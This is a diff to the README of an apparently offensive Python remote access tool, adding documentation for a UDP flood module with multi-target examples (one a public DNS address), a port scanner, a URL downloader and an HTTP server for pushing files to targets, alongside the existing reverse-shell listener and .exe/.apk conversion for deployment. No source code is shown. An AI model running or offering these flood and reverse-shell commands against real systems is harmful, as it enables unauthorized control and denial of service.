@@ -11,6 +11,8 @@
   <img src="https://img.shields.io/badge/Module-HTTP%20Server-FFA7A7?style=flat-square&logo=server">
   <img src="https://img.shields.io/badge/Module-Local%20Exec-FFC2C2?style=flat-square&logo=terminal">
   <img src="https://img.shields.io/badge/Module-Output%20Save-FFDCDC?style=flat-square&logo=save">
+  <img src="https://img.shields.io/badge/Module-UDP%20Flood-FF69B4?style=flat-square&logo=network">
+  <img src="https://img.shields.io/badge/Module-Port%20Scan-FFA500?style=flat-square&logo=eye">
 </p>
 
 <!-- VERSION BADGES -->
@@ -72,6 +74,7 @@
   <a href="#-architecture"><img src="https://img.shields.io/badge/Architecture-FF8C8C?style=for-the-badge&logo=structure&logoColor=white"></a>
   <a href="#-installation"><img src="https://img.shields.io/badge/Installation-FFA7A7?style=for-the-badge&logo=install&logoColor=white"></a>
   <a href="#-how-to-use"><img src="https://img.shields.io/badge/How%20To%20Use-FFC2C2?style=for-the-badge&logo=terminal&logoColor=white"></a>
+  <a href="#-netcat-command-line-arguments"><img src="https://img.shields.io/badge/NetCat%20Args-FF69B4?style=for-the-badge&logo=terminal&logoColor=white"></a>
   <a href="#-commands-reference"><img src="https://img.shields.io/badge/Commands-FFDCDC?style=for-the-badge&logo=command&logoColor=white"></a>
   <a href="#-converting-to-exe-apk"><img src="https://img.shields.io/badge/Convert-Exe%20%7C%20Apk-3b82f6?style=for-the-badge&logo=android&logoColor=white"></a>
 </p>
@@ -82,8 +85,8 @@
 
 **NetCut & Reverse Shell** is a Python-based remote access tool that allows controlling another computer or phone through a reverse shell connection. It consists of two main components:
 
-- **NetCat Listener (`netcat.py`)**: Runs on the attacker's machine to listen for incoming connections
-- **Reverse Shell (`reverce_shell.py`)**: Runs on the target machine to establish a connection back to the listener
+- **NetCat Listener (`netcat.py`)**: Runs on the attacker's machine to listen for incoming connections, and also provides additional utilities like port scanning, UDP flood, file download, and HTTP server.
+- **Reverse Shell (`reverce_shell.py`)**: Runs on the target machine to establish a connection back to the listener.
 
 This tool enables remote command execution, file transfer, HTTP server deployment, and more across Windows, Linux, and Android platforms.
 
@@ -114,6 +117,9 @@ graph LR
 | **Local Execution** | Execute commands on local machine remotely |
 | **Target IP** | Display target machine IP address |
 | **Output Saving** | Save command outputs to file |
+| **UDP Flood** | Simulate UDP flood attacks (educational) |
+| **Port Scanner** | Scan open ports on a remote host |
+| **URL Downloader** | Download files directly from a URL |
 | **Cross-Platform** | Works on Windows, Linux, Android |
 | **File Conversion** | Convert to .exe or .apk for deployment |
 | **Built-in Help** | Comprehensive command help system |
@@ -231,7 +237,81 @@ You can now execute commands on the target machine.
 
 ---
 
-## COMMANDS REFERENCE
+## NETCAT COMMAND LINE ARGUMENTS
+
+The `netcat.py` script includes several standalone utilities that can be used without starting the listener. Below is a complete reference of all available command-line arguments.
+
+| Argument | Description | Example |
+|:---------|:------------|:--------|
+| `-h`, `--help`, `help` | Display help message | `python netcat.py -h` |
+| `-d`, `--download` | Download a file from a URL | `python netcat.py -d https://example.com/file.pdf` |
+| `-s`, `--port-scan` | Scan open ports on a target host | `python netcat.py -s 192.168.1.1` |
+| `--udp-flood` | Launch UDP flood attack (multiple targets separated by commas) | `python netcat.py --udp-flood 192.168.1.100,192.168.1.101` |
+| `-l`, `--listen` | Start listener on specified port (reverse shell mode) | `python netcat.py -l 55555` |
+| `-ss`, `--server` | Start HTTP server to serve a directory | `python netcat.py -ss ./shared_folder` |
+
+### Detailed Usage
+
+#### Help
+```bash
+python netcat.py -h
+# or
+python netcat.py --help
+# or
+python netcat.py help
+```
+Displays the help menu with all available options.
+
+#### Download File from URL
+```bash
+python netcat.py --download https://example.com/sample.pdf
+# or
+python netcat.py -d https://example.com/sample.pdf
+```
+Downloads the file from the specified URL and saves it locally.
+
+#### Port Scan
+```bash
+python netcat.py --port-scan 192.168.1.1
+# or
+python netcat.py -s 192.168.1.1
+```
+Scans common ports on the target host and reports open ones.
+
+#### UDP Flood (Educational Use Only)
+```bash
+# Single target
+python netcat.py --udp-flood 192.168.1.100
+
+# Multiple targets (comma-separated, no spaces)
+python netcat.py --udp-flood 192.168.1.100,192.168.1.101,8.8.8.8
+```
+Launches a UDP flood attack against the specified target(s). During the attack, you can use interactive commands:
+- `list` – show all active targets
+- `kill <target>` – add a new target to the attack
+- `exit` / `q` / `quit` – stop the attack
+
+#### Start Listener (Reverse Shell Mode)
+```bash
+python netcat.py --listen 55555
+# or
+python netcat.py -l 55555
+```
+Starts the NetCat listener on the specified port. This is the primary mode for accepting reverse shell connections from `reverce_shell.py`.
+
+#### Start HTTP Server
+```bash
+python netcat.py --server ./my_folder
+# or
+python netcat.py -ss ./my_folder
+```
+Starts an HTTP server on port 8000 (default) to serve files from the specified directory. Useful for transferring files to the target machine.
+
+---
+
+## COMMANDS REFERENCE (Reverse Shell)
+
+Once the reverse shell is established, the following commands are available on the attacker's side.
 
 ### Command Overview
 
@@ -243,8 +323,6 @@ You can now execute commands on the target machine.
 | `target-ip` | Show target IP address | `target-ip` |
 | `output_save` | Enable/disable output saving | `output_save True` |
 | `help` | Show this help message | `help` |
-
----
 
 ### Detailed Command Reference
 
@@ -597,6 +675,8 @@ This tool is capable of:
 - File transfer and download
 - HTTP server deployment
 - Local and remote command execution
+- UDP flood simulation (educational)
+- Port scanning
 - Cross-platform operation (Windows, Linux, Android)
 
 ### Authorized Use Cases
@@ -701,4 +781,3 @@ For questions, feedback, or responsible disclosure, please open an issue on GitH
   <br>
   <sub>© 2023 NetCut & Reverse Shell. For Authorized Educational Use Only.</sub>
 </p>
-```
